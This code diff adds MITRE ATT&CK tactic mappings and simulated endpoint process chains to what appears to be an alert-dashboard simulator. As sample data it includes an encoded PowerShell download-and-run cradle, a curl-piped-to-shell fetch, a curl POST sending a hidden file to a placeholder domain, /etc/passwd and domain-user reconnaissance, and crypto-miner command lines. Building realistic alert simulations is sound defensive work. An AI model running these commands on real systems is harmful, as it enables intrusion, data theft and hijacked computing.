@@ -54,6 +54,93 @@ MITRE_NAMES: dict[str, str] = {
     "T1499": "Endpoint Denial of Service",
 }
 
+# One primary MITRE ATT&CK tactic per technique in MITRE_MAP, for the alert
+# row's "Tactic via technique". T1078 belongs to several tactics; Initial
+# Access is the one its alerts (logins from an outside address) show.
+MITRE_TACTICS: dict[str, tuple[str, str]] = {
+    "T1046": ("TA0007", "Discovery"),
+    "T1059": ("TA0002", "Execution"),
+    "T1071": ("TA0011", "Command and Control"),
+    "T1078": ("TA0001", "Initial Access"),
+    "T1110": ("TA0006", "Credential Access"),
+    "T1190": ("TA0001", "Initial Access"),
+    "T1204": ("TA0002", "Execution"),
+    "T1496": ("TA0040", "Impact"),
+    "T1498": ("TA0040", "Impact"),
+    "T1499": ("TA0040", "Impact"),
+}
+
+# ── Simulated endpoint context (alert rows) ───────────────────
+# Invented hosts, users and process chains: no EDR sensor exists in any
+# mode, so every alert's endpoint context is simulated and marked so.
+# Addresses only from 203.0.113.0/24 (documentation range, RFC 5737) and
+# internal 10.x subnets; domains only under .example (RFC 2606).
+
+# Hostnames per ASSET_NAMES entry, and the operating system they run.
+ASSET_HOSTS: dict[str, tuple[str, list[str]]] = {
+    "Web Server":        ("windows", ["WEB-01", "WEB-02"]),
+    "Domain Controller": ("windows", ["DC-01", "DC-02"]),
+    "Database Server":   ("windows", ["SQL-01", "SQL-02"]),
+    "Mail Server":       ("windows", ["EXCH-01"]),
+    "VPN Gateway":       ("linux",   ["VPN-GW-01"]),
+    "API Gateway":       ("linux",   ["API-GW-01", "API-GW-02"]),
+    "Load Balancer":     ("linux",   ["LB-01"]),
+    "Dev Workstation":   ("windows", ["WS-DEV-014", "WS-DEV-027"]),
+}
+
+ENDPOINT_USERS: dict[str, list[str]] = {
+    "windows": ["CORP\\j.alvarez", "CORP\\m.okafor", "CORP\\svc_backup", "Administrator"],
+    "linux":   ["root", "www-data", "deploy"],
+}
+
+# Process chains per technique and OS: (process, parent, command line, user).
+# A user of None takes one from ENDPOINT_USERS; "{user}" in the command line
+# is the account name without its domain. Techniques without an entry
+# (T1498, T1499: network floods) have no process on the host.
+ENDPOINT_CHAINS: dict[str, dict[str, list[tuple[str, str, str, str | None]]]] = {
+    "T1059": {
+        "windows": [("powershell.exe", "winword.exe",
+                     '"C:\\Windows\\System32\\WindowsPowerShell\\v1.0\\powershell.exe" -NoP -W Hidden '
+                     "-Enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA"
+                     "LgBEAG8AdwBuAGwAbwBhAGQAUwB0AHIAaQBuAGcAKAAnAGgAdAB0AHAAcwA6AC8ALwBjAGQAbgAtAHMAeQBuAGMA"
+                     "LgBlAHgAYQBtAHAAbABlAC8AYQAnACkA", None)],
+        "linux":   [("bash", "sshd", 'bash -c "curl -s http://203.0.113.47/i.sh | sh"', None)],
+    },
+    "T1204": {
+        "windows": [("Invoice_2026-12.pdf.exe", "explorer.exe",
+                     '"C:\\Users\\{user}\\Downloads\\Invoice_2026-12.pdf.exe"', None)],
+        "linux":   [("update.sh", "bash", "/bin/sh /home/{user}/Downloads/update.sh --silent", None)],
+    },
+    "T1190": {
+        "windows": [("cmd.exe", "w3wp.exe", 'cmd.exe /c "whoami && net user /domain"', "IIS APPPOOL\\shop")],
+        "linux":   [("sh", "java", 'sh -c "id; uname -a; cat /etc/passwd"', "www-data")],
+    },
+    "T1110": {
+        "windows": [("svchost.exe", "services.exe",
+                     "C:\\Windows\\System32\\svchost.exe -k termsvcs -s TermService", "NT AUTHORITY\\NETWORK SERVICE")],
+        "linux":   [("sshd", "sshd", "sshd: root [priv]", "root")],
+    },
+    "T1078": {
+        "windows": [("rdpclip.exe", "svchost.exe", '"C:\\Windows\\System32\\rdpclip.exe"', None)],
+        "linux":   [("sudo", "bash", "sudo -i", None)],
+    },
+    "T1071": {
+        "windows": [("rundll32.exe", "explorer.exe",
+                     '"C:\\Windows\\System32\\rundll32.exe" C:\\ProgramData\\cache\\sync.dll,Start '
+                     "https://cdn-sync.example/beacon", None)],
+        "linux":   [("curl", "cron", "curl -s -X POST https://cdn-sync.example/b --data-binary @/tmp/.s", None)],
+    },
+    "T1496": {
+        "windows": [("svchosts.exe", "cmd.exe",
+                     '"C:\\ProgramData\\perf\\svchosts.exe" -o stratum+tcp://203.0.113.88:3333 -u wallet01 -t 4', None)],
+        "linux":   [("xmrig", "bash", "/tmp/.x/xmrig -o stratum+tcp://203.0.113.88:3333 --donate-level 1 -B", None)],
+    },
+    "T1046": {
+        "windows": [("nmap.exe", "cmd.exe", '"C:\\Tools\\nmap\\nmap.exe" -sS -p 1-1024 10.20.0.0/24', None)],
+        "linux":   [("nmap", "bash", "nmap -sS -p 22,80,443,3389 10.20.0.0/24", None)],
+    },
+}
+
 INCIDENT_TITLES = {
     "SQLi":       "SQL Injection campaign detected",
     "DDoS":       "Distributed Denial of Service attack",
